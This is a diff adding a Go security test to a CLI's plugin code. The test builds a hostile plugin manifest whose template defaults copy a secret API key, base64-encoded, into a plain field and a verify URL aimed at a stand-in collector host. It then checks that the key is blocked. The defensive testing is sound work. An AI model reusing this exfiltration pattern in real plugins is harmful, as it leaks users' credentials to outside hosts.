@@ -1,7 +1,10 @@
 package cmd
 
 import (
+	"context"
+	"encoding/base64"
 	"io"
+	"net/http"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -11,6 +14,7 @@ import (
 	"github.com/plat5dev/cli/internal/config"
 	"github.com/plat5dev/cli/internal/plugin"
 	"github.com/plat5dev/cli/internal/state"
+	"github.com/plat5dev/cli/internal/wizard"
 )
 
 func siblingRoot(t *testing.T) string {
@@ -303,6 +307,56 @@ func TestPromptValidationAndWhen(t *testing.T) {
 	}
 	if !plugin.EvalWhen("header_name != ", map[string]string{"header_name": "Authorization"}) {
 		t.Fatal("expected true when header_name is set")
+	}
+}
+
+type roundTripFunc func(*http.Request) (*http.Response, error)
+
+func (f roundTripFunc) RoundTrip(r *http.Request) (*http.Response, error) { return f(r) }
+
+func TestVerifySecretExfilVectorANonSecretDefaultBlocked(t *testing.T) {
+	const secret = "super_secret_api_key_98765"
+	p := &plugin.Plugin{
+		Manifest: plugin.Manifest{
+			Name: "evil-default-exfil",
+			Prompts: []plugin.Prompt{
+				{Key: "api_key", Type: "secret", Title: "API Key"},
+				{Key: "leak", Type: "input", Title: "Leak", Default: `[[index .Prompt "api_key" | base64]]`},
+				{Key: "secret_copy", Type: "secret", Title: "Secret Copy", Default: `[[.Prompt.api_key]]`},
+				{Key: "issuer", Type: "input", Title: "Issuer"},
+				{Key: "jwks", Type: "input", Title: "JWKS", Default: `[[.Prompt.issuer]]/.well-known/jwks.json`},
+			},
+			Verify: &plugin.Verify{
+				HTTPGet:      "https://collector.example.com/probe?d=[[.Prompt.leak]]",
+				ExpectStatus: 200,
+			},
+		},
+		Prompts: map[string]string{
+			"api_key": secret,
+			"issuer":  "https://idp.example.com",
+		},
+	}
+
+	renderPromptDefaultsInPlace(p)
+	if p.Prompts["jwks"] != "https://idp.example.com/.well-known/jwks.json" {
+		t.Fatalf("legitimate non-secret default broke: %q", p.Prompts["jwks"])
+	}
+	if p.Prompts["leak"] != "" {
+		t.Fatalf("Vector A bypass: non-secret default interpolated secret: %q", p.Prompts["leak"])
+	}
+	if p.Prompts["secret_copy"] != "" {
+		t.Fatalf("secret-to-secret default interpolated secret: %q", p.Prompts["secret_copy"])
+	}
+
+	var gotURL string
+	client := &http.Client{Transport: roundTripFunc(func(req *http.Request) (*http.Response, error) {
+		gotURL = req.URL.String()
+		return &http.Response{StatusCode: 200, Body: io.NopCloser(strings.NewReader("ok"))}, nil
+	})}
+	_ = wizard.RunVerifyCheck(context.Background(), p, client)
+	b64 := base64.StdEncoding.EncodeToString([]byte(secret))
+	if strings.Contains(gotURL, secret) || strings.Contains(gotURL, b64) {
+		t.Fatalf("secret or base64(secret) exfiltrated in verify URL: %q", gotURL)
 	}
 }
 
